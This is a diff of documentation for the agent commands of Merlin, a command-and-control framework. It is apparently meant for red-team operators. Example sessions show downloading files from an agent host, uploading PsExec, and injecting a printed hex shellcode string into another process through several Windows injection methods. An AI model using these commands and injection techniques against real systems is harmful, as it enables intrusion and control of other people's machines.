@@ -4,22 +4,23 @@ The agent menu context is used to interact with a single agent. The Merlin promp
 ```
 Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» help
 
-  COMMAND  |          DESCRIPTION           |            OPTIONS
-+----------+--------------------------------+--------------------------------+
-  cmd      | Execute a command on the agent | cmd ping -c 3 8.8.8.8
-           | (DEPRECIATED)                  |
-  back     | Return to the main menu        |
-  download | Download a file from the agent | download <remote_file>
-  info     | Display all information about  |
-           | the agent                      |
-  kill     | Instruct the agent to die or   |
-           | quit                           |
-  main     | Return to the main menu        |
-  set      | Set the value for one of the   | maxretry, padding, skew, sleep
-           | agent's options                |
-  shell    | Execute a command on the agent | cmd ping -c 3 8.8.8.8
-  upload   | Upload a file to the agent     | upload <local_file>
-           |                                | <remote_file>
+       COMMAND      |          DESCRIPTION           |            OPTIONS              
++-------------------+--------------------------------+--------------------------------+
+  cmd               | Execute a command on the agent | cmd ping -c 3 8.8.8.8           
+                    | (DEPRECIATED)                  |                                 
+  back              | Return to the main menu        |                                 
+  download          | Download a file from the agent | download <remote_file>          
+  execute-shellcode | Execute shellcode              | self, remote, RtlCreateUserThread                    
+  info              | Display all information about  |                                 
+                    | the agent                      |                                 
+  kill              | Instruct the agent to die or   |                                 
+                    | quit                           |                                 
+  main              | Return to the main menu        |                                 
+  set               | Set the value for one of the   | maxretry, padding, skew, sleep  
+                    | agent's options                |                                 
+  shell             | Execute a command on the agent | shell ping -c 3 8.8.8.8         
+  upload            | Upload a file to the agent     | upload <local_file>             
+                    |                                | <remote_file>    
 ```
 
 Available commands:
@@ -82,6 +83,21 @@ Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» back
 Merlin»
 ```
 
+## download
+The `download` command is used to download a file from the host where the agent is running back to the Merlin server. The file will be automatically saved in a folder with a name of the agent's identifier in the `data\agents\c1090dbc-f2f7-4d90-a241-86e0c0217786` directory.
+
+**NOTE:** Because `\` is used to escape a character, file paths require two (i.e `C:\\Windows`)
+
+**NOTE:** Enclose file paths containing a space with quotation marks (i.e. `"C:\\Windows\\Program Files\\"`)
+
+Example:
+```
+Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» download C:\\Windows\\hh.exe
+Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» [-]Created job NXnhJVRUSP for agent c1090dbc-f2f7-4d90-a241-86e0c0217786
+[+]Results for job NXnhJVRUSP
+[+]Successfully downloaded file C:\Windows\hh.exe with a size of 17920 bytes from agent to C:\merlin\data\agents\c1090dbc-f2f7-4d90-a241-86e0c0217786\hh.exe
+Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]»
+```
 ## execute-shellcode
 The `execute-shellcode` command is used to have the Agent execute the provided shellcode. This command became available in version `0.6.4` and is only supported for Windows agents.
 
@@ -97,10 +113,10 @@ The `execute-shellcode` command takes the shellcode you want to execute at the l
 **NOTE** If Cobalt Strike's Beacon is injected using one of these methods, exiting the Beacon will cause the process to die too.
 
 The agent can execute shellcode using one of the following methods:
-  * self
-  * remote
-  * RtlCreateUserThread
-  * UserAPC
+  * [self](#self)
+  * [remote](#remote)
+  * [RtlCreateUserThread](#RtlCreateUserThread)
+  * [UserAPC](#UserAPC)
 
 ### self
 The `self` method allocates space within the Merlin Agent process and executes the shellcode. 
@@ -135,7 +151,7 @@ Syntax is `execute-shellcode rtlcreateuserthread <PID> <SHELLCODE>` where PID is
 
 Example:
 ```
-Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» execute-shellcode rtlcreateuserthread 6560 \x50\x51\x52\x53\x56\x57\x55\x6A\x60\x5A\x68\x63\x61\x6C\x63\x54\x59\x48\x83\xEC\x28\x65\x48\x8B\x32\x48\x8B\x76\x18\x48\x8B\x76\x10\x48\xAD\x48\x8B\x30\x48\x8B\x7E\x30\x03\x57\x3C\x8B\x5C\x17\x28\x8B\x74\x1F\x20\x48\x01\xFE\x8B\x54\x1F\x24\x0F\xB7\x2C\x17\x8D\x52\x02\xAD\x81\x3C\x07\x57\x69\x6E\x45\x75\xEF\x8B\x74\x1F\x1C\x48\x01\xFE\x8B\x34\xAE\x48\x01\xF7\x99\xFF\xD7\x48\x83\xC4\x30\x5D\x5F\x5E\x5B\x5A\x59\x58\xC3
+Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» execute-shellcode RtlCreateUserThread 6560 \x50\x51\x52\x53\x56\x57\x55\x6A\x60\x5A\x68\x63\x61\x6C\x63\x54\x59\x48\x83\xEC\x28\x65\x48\x8B\x32\x48\x8B\x76\x18\x48\x8B\x76\x10\x48\xAD\x48\x8B\x30\x48\x8B\x7E\x30\x03\x57\x3C\x8B\x5C\x17\x28\x8B\x74\x1F\x20\x48\x01\xFE\x8B\x54\x1F\x24\x0F\xB7\x2C\x17\x8D\x52\x02\xAD\x81\x3C\x07\x57\x69\x6E\x45\x75\xEF\x8B\x74\x1F\x1C\x48\x01\xFE\x8B\x34\xAE\x48\x01\xF7\x99\xFF\xD7\x48\x83\xC4\x30\x5D\x5F\x5E\x5B\x5A\x59\x58\xC3
 [-]Created job CCWrmdLIFQ for agent c1090dbc-f2f7-4d90-a241-86e0c0217786
 Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» [+]Results for job CCWrmdLIFQ
 [+]Shellcode executed successfully
@@ -145,7 +161,7 @@ The `userapc` method creates a thread in another process using the [QueueUserAPC
 
 Syntax is `execute-shellcode userapc <PID> <SHELLCODE>` where PID is the Process ID you want to execute the shellcode under.
 
-**NOTE:** This method is highly unstable and therefore was intentionally not added to the tab completion list of available methods. The current implementation requires the process to have more than 1 thread. All remaining threads will have a user-mode APC queued to execute the shellcode and could result in multiple instance of execution. This method frequently causes processes to crash. Additionally, the shellcode might not execute at all if none of the threads were in an alertable state. The `svchost.exe` process usually provides a little better choice, but still not guaranteed. 
+**NOTE:** This method is highly unstable and therefore was intentionally not added to the tab completion list of available methods. The current implementation requires the process to have more than 1 thread. All remaining threads will have a user-mode APC queued to execute the shellcode and could result in multiple instances of execution. This method frequently causes processes to crash. Additionally, the shellcode might not execute at all if none of the threads were in an alertable state. The `svchost.exe` process usually provides a little better choice, but still not guaranteed. 
 
 Example:
 ```
@@ -155,16 +171,6 @@ Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» [+]Results for job NPQGRnt
 [+]Shellcode executed successfully
 ```
 
-## download
-The `download` command is used to download a file from the host where the agent is running back to the Merlin server. The file will be automatically saved in a folder with a name of the agent's identifier in the `data\agents\c1090dbc-f2f7-4d90-a241-86e0c0217786` directory.
-Example:
-```
-Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» download C:\Windows\hh.exe
-Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» [-]Created job NXnhJVRUSP for agent c1090dbc-f2f7-4d90-a241-86e0c0217786
-[+]Results for job NXnhJVRUSP
-[+]Successfully downloaded file C:\Windows\hh.exe with a size of 17920 bytes from agent to C:\merlin\data\agents\c1090dbc-f2f7-4d90-a241-86e0c0217786\hh.exe
-Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]»
-```
 
 ## info
 The `info` command is used to get information about a specific agent.
@@ -303,9 +309,14 @@ The `quit` command is used to exit out of the Merlin Server application. This is
 
 ## upload
 The `upload` command is used to upload a file _from_ the Merlin server _to_ the host where the Merlin agent is running. The command is called by proving the location of the file on the Merlin server followed by the location to save the file on the host where the Merlin agent is running.
+
+**NOTE:** Because `\` is used to escape a character, file paths require two (i.e `C:\\Windows`)
+
+**NOTE:** Enclose file paths containing a space with quotation marks (i.e. `"C:\\Windows\\Program Files\\"`)
+
 Example:
 ```
-Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» upload C:\SysinternalsSuite\PsExec.exe C:\Windows\PsExec.exe
+Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» upload C:\\SysinternalsSuite\\PsExec.exe C:\\Windows\\PsExec.exe
 Merlin[agent][c1090dbc-f2f7-4d90-a241-86e0c0217786]» [-]Created job vXJsZdZLPP for agent c1090dbc-f2f7-4d90-a241-86e0c0217786
 ```
 
